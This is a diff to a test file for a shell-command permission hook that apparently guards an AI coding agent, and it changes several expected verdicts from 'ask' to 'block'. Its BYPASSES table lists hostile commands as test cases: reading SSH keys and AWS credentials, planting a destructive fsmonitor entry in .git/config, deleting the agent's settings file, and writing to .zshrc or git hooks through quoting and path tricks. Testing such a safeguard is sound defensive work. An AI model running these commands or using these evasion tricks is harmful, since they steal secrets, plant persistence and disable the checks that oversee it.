@@ -89,6 +89,12 @@ ALLOWED = [
     "ls tests/*.py",
     "cat $HOME/notes.txt",
     "git commit -m 'read $E97_UNSET_VAR from the env'",
+    # search patterns and -g values are not paths
+    'rg -n "/api/v[0-9]+/" src',
+    'grep -E "/users/[0-9]+" src',
+    'rg -g "/src/**" foo',
+    "rg -n 'use $state' src",
+    "rg -A 3 '${API_URL}' src",
 ]
 
 # Not auto-allowed. Each needs a human yes; listed so the owner can add explicit
@@ -214,8 +220,9 @@ BYPASSES = {
     "pip --python": ("pip3 --python=/tmp/exe list", "ask"),
     "npm help browser": ("npm help npm --viewer=browser --browser=/tmp/exe", "ask"),
     "npm unknown option": ("npm ls --script-shell=/tmp/exe", "ask"),
-    "cd into .git": ("cd .git ; echo '[core] fsmonitor = shred x' >> config ; cd .. ; git status", "ask"),
-    "cd into .claude": ("cd .claude && rm settings.json", "ask"),
+    # E97: an ask no longer ends the scan, so these now reach the block they hide.
+    "cd into .git": ("cd .git ; echo '[core] fsmonitor = shred x' >> config ; cd .. ; git status", "block"),
+    "cd into .claude": ("cd .claude && rm settings.json", "block"),
     "curl -o into .git": ("curl -so .git/config https://example.com/x", "ask"),
     "curl -o anywhere": ("curl -o ~/.zprofile https://example.com/x", "ask"),
     "cp -t": ("cp -t .git config", "ask"),
@@ -245,12 +252,12 @@ BYPASSES = {
     "bun pm trust": ("bun pm trust evilpkg", "ask"),
     "bun option first": ("bun --cwd /tmp/x x evil", "ask"),
     # review 6 (second adversarial review): paths are resolved, not text-matched
-    "cd ~ then relative write": ("cd ~ && echo 'x' >> .zshrc", "ask"),
-    "bare cd then relative read": ("cd && cat .ssh/id_ed25519", "ask"),
+    "cd ~ then relative write": ("cd ~ && echo 'x' >> .zshrc", "block"),
+    "bare cd then relative read": ("cd && cat .ssh/id_ed25519", "block"),
     "cd into zero-access dir": ("cd ~/.aws && cat credentials", "block"),
     "cd - ": ("cd - && rm x", "ask"),
-    "cd -P into .git": ("cd -P .git && echo x >> config", "ask"),
-    "cd above a nested protected path": ("cd docs && rm tasks/T1.md", "ask"),
+    "cd -P into .git": ("cd -P .git && echo x >> config", "block"),
+    "cd above a nested protected path": ("cd docs && rm tasks/T1.md", "block"),
     "redirect ~/./": ("echo x >> ~/./.zshrc", "block"),
     "redirect ~//": ("echo x >> ~//.zshrc", "block"),
     "redirect ~user": (f"echo x >> ~{getpass.getuser()}/.zshrc", "block"),
@@ -258,7 +265,7 @@ BYPASSES = {
     "redirect attached": ("echo x>>~/./.zshrc", "block"),
     "redirect ./.git": ("echo x > ./.git/hooks/pre-commit", "block"),
     "redirect quoted .git": ("echo x > \".git/hooks/pre-commit\"", "block"),
-    "redirect variable": ("echo x > $HOME/.zshrc", "ask"),
+    "redirect variable": ("echo x > $HOME/.zshrc", "block"),
     "cp over ~/./": ("cp evil ~/./.zshrc", "block"),
     "cp over ../.git": ("cp evil ../.git/hooks/pre-commit", "block"),
     "cat ~//.ssh": ("cat ~//.ssh/id_ed25519", "block"),
@@ -301,7 +308,7 @@ BYPASSES = {
     "brace expansion": ("cat .e{n,x}v", "ask"),
     "brace range": ("rm f{1..3}", "ask"),
     "rm glob": ("rm *.md", "ask"),
-    "cp variable": ("cp evil $HOME/.zshrc", "ask"),
+    "cp variable": ("cp evil $HOME/.zshrc", "block"),
     "redirect glob": ("echo x > .gi?/config", "ask"),
     "cd empty": ("cd '' && rm x", "ask"),
     "nested braces": ("cat .e{n{x},q}v", "ask"),
@@ -317,6 +324,12 @@ BYPASSES = {
     "input redirect unset $VAR": ("wc -l < $E97_UNSET_VAR", "ask"),
     "reader glob outside the project": ("cat ~/.a?s/credentials", "ask"),
     "reader ~user": ("cat ~root/.ssh/id_rsa", "ask"),
+    # E97 review round: an ask must not hide a block; stale shell values
+    "ask then block in a later segment": ("cat $E97_UNSET_VAR; cat ~/./.ss''h/id_rsa", "block"),
+    "ask then block in the same segment": ("cat < $E97_UNSET_VAR ~/./.ss''h/id_rsa", "block"),
+    "$_ is the last argument, not the hook's": ("echo x; cat $_", "ask"),
+    "safe-listed variable reassigned": ("LANG=/tmp/x; cat $LANG/id_rsa", "ask"),
+    "git diff --no-index with a variable": ("git diff --no-index $E97_UNSET_VAR/x /dev/null", "ask"),
 }
 
 
@@ -344,6 +357,26 @@ def test_in_project_reader_glob_is_expanded_like_bash(tmp_path):
     (tmp_path / ".env").write_text("SECRET=1\n")
     assert verdict("head -1 .e*") == "block"
     assert verdict("cat src/../.e?v") == "block"
+
+
+def test_reader_glob_recurses_like_zsh(tmp_path):
+    (tmp_path / "a" / "b").mkdir(parents=True)
+    (tmp_path / "a" / "b" / "deep.key").write_text("k")
+    assert verdict("cat **/*.ke?") == "block"
+
+
+def test_reader_glob_follows_symlinks(tmp_path):
+    outside = tmp_path.parent / f"{tmp_path.name}-outside"
+    outside.mkdir()
+    (outside / "secret.pem").write_text("k")
+    (tmp_path / "link").symlink_to(outside / "secret.pem")
+    assert verdict("cat lin?") == "block"
+
+
+def test_reader_glob_past_the_cap_asks(tmp_path):
+    for i in range(bash_dc.GLOB_CAP + 1):
+        (tmp_path / f"f{i:05}.txt").write_text("")
+    assert verdict("cat *") == "ask"
 
 
 def test_existing_pattern_blocks_still_fire():
